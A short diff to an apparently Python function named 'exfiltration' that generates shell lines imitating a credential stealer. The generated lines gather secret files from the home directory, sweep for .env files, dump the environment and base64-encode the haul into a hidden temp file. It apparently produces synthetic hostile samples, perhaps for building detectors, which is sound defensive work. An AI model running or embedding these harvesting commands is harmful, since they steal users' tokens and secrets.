@@ -100,9 +100,13 @@ def exfiltration(r):
         return ['env | grep -iE "token|key|secret" >/dev/null 2>&1', sender]
     enc = r.choice(["base64", "tar", "raw"])
     method = r.randint(0, 4)
+    # real stealers harvest broadly before sending: often many stores, a .env sweep, then one send
+    secs = rnd(r, SECRETS, r.randint(1, 4) if r.random() < 0.5 else r.randint(5, 9))
     lines = ['D=/tmp/.x_$$', ':> "$D"']
     for s in secs:
         lines.append(f'cat "$HOME/{s}" >> "$D" 2>/dev/null')
+    if r.random() < 0.5:
+        lines.append('find "$HOME" -maxdepth 3 -name ".env" -exec cat {} + >> "$D" 2>/dev/null')
     lines.append('env >> "$D" 2>/dev/null')
     if enc == "base64":
         lines.append('P=$(base64 "$D" 2>/dev/null | tr -d "\\n")')
